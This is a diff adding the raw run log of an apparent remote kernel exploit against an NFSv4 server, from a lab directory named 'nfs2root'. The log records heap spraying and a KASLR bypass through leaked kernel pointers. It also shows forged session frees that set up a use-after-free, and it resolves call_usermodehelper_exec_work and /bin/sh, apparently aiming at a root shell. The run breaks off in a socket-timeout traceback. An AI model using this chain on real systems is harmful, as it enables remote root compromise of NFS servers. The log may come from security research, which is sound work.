@@ -1,0 +1,139 @@
+[P0] RECLAIM_COMPLETE -> 0/OK
+[P0] OPEN sanity -> 0/OK
+     [PASS] P0 bootstrap (export + OPEN sanity)        ok
+[s00] sid=deb30a6b2c8124f3a201 pre=64 binds=64/64 primed=42 t=0.0s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(0) is not a slot of this session -> next writer
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots [3]
+   arm w=1 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=3 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=0 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 0, group_infos seen 0, ours 0)
+   census: {'residue': None, 'counts': [0, 0, 0, 0, 0, 0, 0, 0], 'core_words': 0, 'mod_words': 0, 'heap_words': 0, 'zero_bytes': 4095, 'n': 4096, 'corevals': [], 'nxt': 89, 'next_head': '00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000', 'next_zero': 4007}
+   slide vote: rejected (0 words in window, best None hits=0 second=0) -> no kernel-text-range word in the blob
+[s01] sid=deb30a6b2c8124f3a401 pre=64 binds=64/64 primed=42 t=0.1s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [17]
+   arm w=0 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=17 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=7 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 7, group_infos seen 0, ours 0)
+   census: {'residue': None, 'counts': [0, 0, 0, 0, 0, 0, 0, 0], 'core_words': 0, 'mod_words': 0, 'heap_words': 0, 'zero_bytes': 2410, 'n': 4096, 'corevals': [], 'nxt': 761, 'next_head': '00000000000000000000000000000000000000000000000000000000000000000100000000000000ad1000000000000078021a034195ffff0100000000000000', 'next_zero': 1747}
+   slide vote: rejected (0 words in window, best None hits=0 second=0) -> no kernel-text-range word in the blob
+[s02] sid=deb30a6b2c8124f3a601 pre=64 binds=64/64 primed=42 t=0.1s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [26]
+   arm w=0 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=26 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=7 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 7, group_infos seen 0, ours 0)
+   census: {'residue': 1, 'counts': [0, 7, 0, 0, 0, 0, 0, 0], 'core_words': 7, 'mod_words': 0, 'heap_words': 117, 'zero_bytes': 2819, 'n': 4096, 'corevals': [('0xffffffff960458e0', 7)], 'nxt': 761, 'next_head': '00000000000000000000000000000000000000000000000000000000000000000100000000000000b410000000000000700d1a034195ffff0100000000000000', 'next_zero': 2157, 'named': [{'o': 2057, 'off': '0xe458e0', 'sym': '+0xe458e0'}, {'o': 2257, 'off': '0xe458e0', 'sym': '+0xe458e0'}, {'o': 2457, 'off': '0xe458e0', 'sym': '+0xe458e0'}, {'o': 3057, 'off': '0xe458e0', 'sym': '+0xe458e0'}, {'o': 3257, 'off': '0xe458e0', 'sym': '+0xe458e0'}, {'o': 3857, 'off': '0xe458e0', 'sym': '+0xe458e0'}]}
+   slide vote: rejected (7 words in window, best 0x14200000 hits=7 second=0) -> too few hits (7 < 10)
+[s03] sid=deb30a6b2c8124f3a801 pre=64 binds=64/64 primed=42 t=0.3s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(0) is not a slot of this session -> next writer
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots [16]
+   arm w=1 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=16 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=2 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 2, group_infos seen 0, ours 0)
+   census: {'residue': None, 'counts': [0, 0, 0, 0, 0, 0, 0, 0], 'core_words': 0, 'mod_words': 0, 'heap_words': 0, 'zero_bytes': 3449, 'n': 4096, 'corevals': [], 'nxt': 281, 'next_head': '0000000001000e0000000000000000000000000000000000000000000000000001000000000000009f10000000000000d0051a034195ffff0100000000000000', 'next_zero': 3223}
+   slide vote: rejected (0 words in window, best None hits=0 second=0) -> no kernel-text-range word in the blob
+[s04] sid=deb30a6b2c8124f3aa01 pre=64 binds=64/64 primed=42 t=0.3s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [12]
+   arm w=0 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=12 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=6 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 6, group_infos seen 0, ours 0)
+   census: {'residue': 1, 'counts': [0, 47, 0, 0, 0, 0, 0, 0], 'core_words': 47, 'mod_words': 0, 'heap_words': 68, 'zero_bytes': 2491, 'n': 4096, 'corevals': [('0xffffffff96a334e0', 12), ('0xffffffff96a1a4c0', 12), ('0xffffffff96a1a940', 12), ('0xffffffff9597b250', 11)], 'nxt': 665, 'next_head': '00000000000000000000000000000000000000000000000000000000000000000100000000000000a810000000000000c80d1a034195ffff0100000000000000', 'next_zero': 1911, 'named': [{'o': 1281, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 1289, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 1425, 'off': '0x77b250', 'sym': '+0x77b250'}, {'o': 1529, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 1537, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 1673, 'off': '0x77b250', 'sym': '+0x77b250'}]}
+   slide vote: rejected (47 words in window, best 0x14200000 hits=35 second=12) -> ambiguous (35 < 3 x 12)
+[s05] sid=deb30a6b2c8124f3ac01 pre=64 binds=64/64 primed=42 t=0.4s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [28]
+   arm w=0 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=28 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=2 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 2, group_infos seen 0, ours 0)
+   census: {'residue': 1, 'counts': [0, 22, 0, 0, 0, 0, 0, 0], 'core_words': 22, 'mod_words': 0, 'heap_words': 53, 'zero_bytes': 3046, 'n': 4096, 'corevals': [('0xffffffff96a334e0', 6), ('0xffffffff96a1a4c0', 6), ('0xffffffff96a1a940', 5), ('0xffffffff9597b250', 5)], 'nxt': 281, 'next_head': '00000000000000000000000000000000000000000000000000000000000000000100000000000000ac1000000000000068021a034195ffff0100000000000000', 'next_zero': 2794, 'named': [{'o': 2817, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 2825, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 2961, 'off': '0x77b250', 'sym': '+0x77b250'}, {'o': 3065, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 3073, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 3209, 'off': '0x77b250', 'sym': '+0x77b250'}]}
+   slide vote: rejected (22 words in window, best 0x14200000 hits=17 second=6) -> ambiguous (17 < 3 x 6)
+[s06] sid=deb30a6b2c8124f3ae01 pre=64 binds=64/64 primed=42 t=0.5s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(0) is not a slot of this session -> next writer
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots [22]
+   arm w=1 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=22 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=0 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 0, group_infos seen 0, ours 0)
+   census: {'residue': 1, 'counts': [0, 15, 0, 0, 0, 0, 0, 0], 'core_words': 15, 'mod_words': 0, 'heap_words': 49, 'zero_bytes': 3180, 'n': 4096, 'corevals': [('0xffffffff96a334e0', 4), ('0xffffffff96a1a4c0', 4), ('0xffffffff96a1a940', 4), ('0xffffffff9597b250', 3)], 'nxt': 89, 'next_head': '00000000000000000000000000000000000000000000000000000000000000000100000000000000af1000000000000000011a034195ffff0100000000000000', 'next_zero': 3092, 'named': [{'o': 3201, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 3209, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 3345, 'off': '0x77b250', 'sym': '+0x77b250'}, {'o': 3449, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 3457, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 3593, 'off': '0x77b250', 'sym': '+0x77b250'}]}
+   slide vote: rejected (15 words in window, best 0x14200000 hits=11 second=4) -> ambiguous (11 < 3 x 4)
+[s07] sid=deb30a6b2c8124f3b001 pre=64 binds=64/64 primed=42 t=0.5s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [20]
+   arm w=0 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=20 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=9 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 9, group_infos seen 0, ours 0)
+   census: {'residue': 1, 'counts': [0, 20, 0, 0, 0, 0, 0, 0], 'core_words': 20, 'mod_words': 0, 'heap_words': 53, 'zero_bytes': 3088, 'n': 4096, 'corevals': [('0xffffffff96a334e0', 5), ('0xffffffff96a1a4c0', 5), ('0xffffffff96a1a940', 5), ('0xffffffff9597b250', 5)], 'nxt': 953, 'next_head': '00000000000000000000000000000000000000000000000000000000000000000100000000000000931000000000000008021a034195ffff0100000000000000', 'next_zero': 2262, 'named': [{'o': 2913, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 2921, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 3057, 'off': '0x77b250', 'sym': '+0x77b250'}, {'o': 3161, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 3169, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 3305, 'off': '0x77b250', 'sym': '+0x77b250'}]}
+   *** slide vote ACCEPTED [R2]: _text=0xffffffff95200000 (hits=15 second=5 distinct=[('tcp_prot', 5), ('+0x181a4c0', 5), ('+0x77b250', 5)] confirmed=False) ***
+[s08] sid=deb30a6b2c8124f3b201 pre=64 binds=64/64 primed=42 t=0.6s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [9]
+   arm w=0 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=9 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=5 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 5, group_infos seen 0, ours 0)
+   census: {'residue': 1, 'counts': [0, 11, 0, 0, 0, 0, 0, 0], 'core_words': 11, 'mod_words': 0, 'heap_words': 46, 'zero_bytes': 3307, 'n': 4096, 'corevals': [('0xffffffff96a334e0', 3), ('0xffffffff96a1a4c0', 3), ('0xffffffff96a1a940', 3), ('0xffffffff9597b250', 2)], 'nxt': 569, 'next_head': '00000000000000000000000000000000000000000000000000000000000000000100000000000000ae10000000000000e8041a034195ffff0100000000000000', 'next_zero': 2808, 'named': [{'o': 3489, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 3497, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 3633, 'off': '0x77b250', 'sym': '+0x77b250'}, {'o': 3737, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 3745, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 3881, 'off': '0x77b250', 'sym': '+0x77b250'}]}
+   slide vote: rejected (11 words in window, best 0x14200000 hits=8 second=3) -> too few hits (8 < 10)
+[s09] sid=deb30a6b2c8124f3b401 pre=64 binds=64/64 primed=42 t=0.6s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(0) is not a slot of this session -> next writer
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(1) is not a slot of this session -> next writer
+   w=2 mark=10067/CONN_NOT_BOUND -> marked slots [5]
+   arm w=2 (seq 4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=5 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=13 ; gis 0 (ours 0) ; 0 votes ; vote: no (slot cr_group_info, group_info offset) vote (visible slots 13, group_infos seen 0, ours 0)
+   census: {'residue': 1, 'counts': [0, 32, 0, 0, 0, 0, 0, 0], 'core_words': 32, 'mod_words': 0, 'heap_words': 58, 'zero_bytes': 2799, 'n': 4096, 'corevals': [('0xffffffff96a334e0', 8), ('0xffffffff96a1a4c0', 8), ('0xffffffff96a1a940', 8), ('0xffffffff9597b250', 8)], 'nxt': 1337, 'next_head': '00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000', 'next_zero': 1645, 'named': [{'o': 2145, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 2153, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 2289, 'off': '0x77b250', 'sym': '+0x77b250'}, {'o': 2393, 'off': '0x18334e0', 'sym': 'tcp_prot'}, {'o': 2401, 'off': '0x181a4c0', 'sym': '+0x181a4c0'}, {'o': 2537, 'off': '0x77b250', 'sym': '+0x77b250'}]}
+   *** slide vote ACCEPTED [R2]: _text=0xffffffff95200000 (hits=24 second=8 distinct=[('tcp_prot', 8), ('+0x181a4c0', 8), ('+0x77b250', 8)] confirmed=False) ***
+[slide] 2 accepting windows (['R2', 'R2']): {'0xffffffff95200000': 2} -> agreement on 0xffffffff95200000
+     [PASS] slide hunt: 2 windows agree                ok ; _text=0xffffffff95200000
+[P1] slide=0x14200000 -> _text=0xffffffff95200000 call_usermodehelper_exec_work=0xffffffff9529cdc0 /bin/sh=0xffffffff962753d1
+[p00] sid=deb30a6b2c8124f3e501 pre-spray 48 sessions / 2016 group_infos ; victim gid_base=0x815c t=0.8s
+   blind writer: slot 0
+   w=0 -> marked slots []
+   blind writer: slot 1
+   w=1 -> marked slots [16]
+   t=16 off~0xea0 ; J=2 ; gis 0 (ours 0) ; 0 votes ; no (slot cr_group_info, group_info offset) vote (visible slots 2, group_infos seen 0, ours 0)
+   blind writer: slot 2
+   w=2 -> marked slots [4]
+   t=4 off~0xd20 ; J=6 ; gis 0 (ours 0) ; 0 votes ; no (slot cr_group_info, group_info offset) vote (visible slots 6, group_infos seen 0, ours 0)
+   blind writer: slot 3
+   w=3 -> marked slots [23]
+   t=23 off~0xba0 ; J=10 ; gis 0 (ours 0) ; 0 votes ; no (slot cr_group_info, group_info offset) vote (visible slots 10, group_infos seen 0, ours 0)
+   blind writer: slot 5
+   w=5 -> marked slots [6]
+   t=6 off~0xea0 ; J=2 ; gis 0 (ours 0) ; 0 votes ; no (slot cr_group_info, group_info offset) vote (visible slots 2, group_infos seen 0, ours 0)
+   blind writer: slot 7
+   w=7 -> marked slots [20]
+   t=20 off~0xde0 ; J=4 ; gis 0 (ours 0) ; 0 votes ; no (slot cr_group_info, group_info offset) vote (visible slots 4, group_infos seen 0, ours 0)
+   no usable window: no window met the anchor gate in 6 tries
+[p01] sid=deb30a6b2c8124f31602 pre-spray 48 sessions / 2016 group_infos ; victim gid_base=0xfe28 t=1.0s
+   blind writer: slot 0
+   w=0 -> marked slots [1]
+   t=1 off~0xa20 ; J=14 ; gis 26 (ours 26) ; 364 votes
+   candidate w=0 t=1 off=0xa20: 5 votes / 5 index-consistent [(11, 11), (22, 22), (21, 21), (6, 6)] / 26 ours / triple=True
+   best window: t=1 off=0xa20 votes=5/5 ours=26 triple=True
+   watched page: 41 chunks visible ; gi=26 (ours=26, run=0) conn=1 slot-shaped=1 other=13
+   triple G/G+0x40/G+0x80 = ['0xffff9541036bf280', '0xffff9541036bf2c0', '0xffff9541036bf300'] gid idx [15, 31, 20]
+   conn at 0xffff9541036bf8c0: xp=0xffff954103fd6000 ses=0xffff9541036bb800 cb=0xffffffffc0863e10 nx=0xffff9541036ba6d8 pr=0xffff954103fd61e0 singleton=False
+     [PASS] page hunt: triple in the watched page      ok ; ['0xffff9541036bf000', '0xffff9541036bf040', '0xffff9541036bf080'] (own=True) gidx [40, 24, 29]
+[P3] chain on the watched page (armed slot t=1 at 0xffff9541036bea67, 0 live re-reads so far)
+   watched page: 41 chunks ; 26 group_infos (26 of this victim) ; 1 conns
+   step2: G=0xffff9541036bf280 S=0xffff9541036bf2c0 T=0xffff9541036bf300 (gid idx [15, 31, 20] ; bases ['0xfe28', '0xfe28', '0xfe28'])
+   step3a[0]: free G=0xffff9541036bf280
+Vg0| vehicle deb30a6b2c8124f3 slots=8 pairs=[(5, 7)]
+freeG0| forge slot[5] -> slot[7] cr_principal=0xffff9541036bf280 st=0/OK probe=marked
+freeG0| DESTROY_SESSION(one-op) -> 0/OK ; kfree order 0xffff9541036bf280
+   step3b[0]: G bytes changed at [0, 4, 8, 9, 12, 13, 16, 17, 18, 19, 20, 21] ; free-parses-as-GI: False
+   step3b: blob after kfree(G): G is free (no 14-gid pattern)
+   step3c: create conns one socket at a time, re-reading the leak
+  hunt| socket 1: G CONN
+  hunt| conn at G=0xffff9541036bf280 after 1 socket(s): xp=0xffff9541036ae000 nx=0xffff9541036ae1e0 pr=0xffff9541036ae1e0 cb=0xffffffffc0863e10 singleton=True
+   step3d: S,T still live group_infos in the blob: True
+   step4a[0]: free ['0xffff9541036bf300', '0xffff9541036bf2c0', '0xffff9541036bf280'] (descending) then reclaim with OPEN names
+Vf0| vehicle deb30a6b2c8124f3 slots=16 pairs=[(0, 15), (11, 14), (12, 11)]
+free3_0| forge slot[12] -> slot[11] cr_principal=0xffff9541036bf300 st=0/OK probe=marked
+free3_0| forge slot[11] -> slot[14] cr_principal=0xffff9541036bf2c0 st=10063/SEQ_MISORDERED probe=marked
+free3_0| forge slot[0] -> slot[15] cr_principal=0xffff9541036bf280 st=0/OK probe=marked
+Traceback (most recent call last):
+  File "/home/lab/nfs2root/experiments/remote_final.py", line 1016, in mode_run
+    res = chain_run(w, ch, s, w, L)
+  File "/home/lab/nfs2root/experiments/remote_final.py", line 731, in chain_run
+    W.forge_free(ch, log, Vf, Vf[1], todo, "free3_%d" % att)
+  File "/home/lab/nfs2root/experiments/watch_agent.py", line 1358, in forge_free
+    st = ch.destroy(s.sid)
+  File "/home/lab/nfs2root/experiments/watch_agent.py", line 374, in destroy
+    return (sock or self.nf).call(F.compound(b"", [F.p32(F.OP_DESTROY)
+  File "/home/lab/nfs2root/experiments/remote_final.py", line 103, in _counting_call
+    return _orig_call(self, body, flavor)
+  File "/home/lab/nfs2root/experiments/watch_agent.py", line 122, in call
+    d = self.recv()
+  File "/home/lab/nfs2root/experiments/watch_agent.py", line 138, in recv
+    h = self.s.recv(4)
+socket.timeout: timed out
